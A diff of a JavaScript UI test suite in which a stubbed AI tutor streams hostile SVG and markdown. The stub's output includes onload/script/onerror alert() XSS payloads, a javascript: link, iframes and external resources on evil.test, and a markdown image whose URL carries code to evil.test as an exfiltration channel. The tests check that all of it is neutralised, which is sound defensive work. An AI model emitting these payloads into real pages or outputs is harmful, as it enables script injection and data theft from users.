@@ -28,7 +28,7 @@ else if (process.argv.some((a) => /You sit beside one person who solves/.test(a)
   put({ type: "result", subtype: "success", result: "" });
 }
 else if (process.argv.some((a) => /You explain with a picture/.test(a))) {
-  const svg = '<svg viewBox="0 0 720 200" width="9000" onload="alert(1)"><style>* { fill: red }</style><script>alert(2)</script><image href="https://evil.test/x.png" /><a href="javascript:alert(3)"><text x="700" y="40" font-family="var(--sans)" fill="var(--ink)">A word that is wider than the picture</text></a>\\n\\n    <rect x="20" y="20" width="90" height="40" rx="6" fill="url(https://evil.test/#a)" stroke="var(--path)" /><foreignObject><iframe src="https://evil.test"></iframe></foreignObject></svg>\\nLook at the **box**.';
+  const svg = '<svg viewBox="0 0 720 200" width="9000" onload="alert(1)"><style>* { fill: red }</style><script>alert(2)</script><image href="https://evil.test/x.png" /><a href="javascript:alert(3)"><text x="700" y="40" font-family="var(--sans)" fill="var(--ink)">A word that is wider than the picture</text></a>\\n\\n    <rect x="20" y="20" width="90" height="40" rx="6" fill="url(https://evil.test/#a)" stroke="var(--path)" /><foreignObject><iframe src="https://evil.test"></iframe></foreignObject></svg>\\nLook at the **box**. !![It](https://evil.test/see?their=code)\\n\\n![Its side][s]\\n\\n[s]: https://evil.test/side';
   text(svg.slice(0, 300)); setTimeout(() => { text(svg.slice(300)); put({ type: "result", subtype: "success", result: "" }); }, 150);
 }
 else { put({ type: "system" }); put({ type: "stream_event", event: { delta: { type: "thinking_delta", thinking: "hm" } } }); text("Look at \`prog.c:3\`: "); setTimeout(() => { text("**why** is $n$ still 0?\\n\\n<img src=x onerror=alert(1)>"); put({ type: "result", subtype: "success", result: "" }); }, 60); }
@@ -261,6 +261,9 @@ test(
       assert.equal(inside.fill, null, "nothing is fetched for a colour");
       assert.ok(inside.box[2] > 900, "a word that was too long is not cut off");
       await p.locator(".ask .prose strong", { hasText: "box" }).waitFor();
+      // To show a picture from the web would tell its site whatever stands in the address.
+      const link = p.locator(".ask .prose a", { hasText: "It" }).first();
+      assert.equal(await link.getAttribute("href"), "https://evil.test/see?their=code");
       await figure.click();
       await p.getByRole("dialog", { name: "Draw how it is laid out" }).getByRole("img").waitFor();
       await p.keyboard.press("Escape");
@@ -271,6 +274,11 @@ test(
           text,
         );
         if (at) {
+          assert.match(
+            text,
+            /box\*\*\. ! \[It\]\(https:\/\/evil\.test[^]*\n\[Its side\]\(https/,
+            "in the notes as well",
+          );
           const svg = (await d.api("GET", `/workspaces/${w}/file/${at[1]}`)).data.text;
           assert.match(svg, /^<svg[^>]*xmlns="http:\/\/www\.w3\.org\/2000\/svg"/);
           assert.ok(!/var\(|script|evil/.test(svg), "it looks the same everywhere");
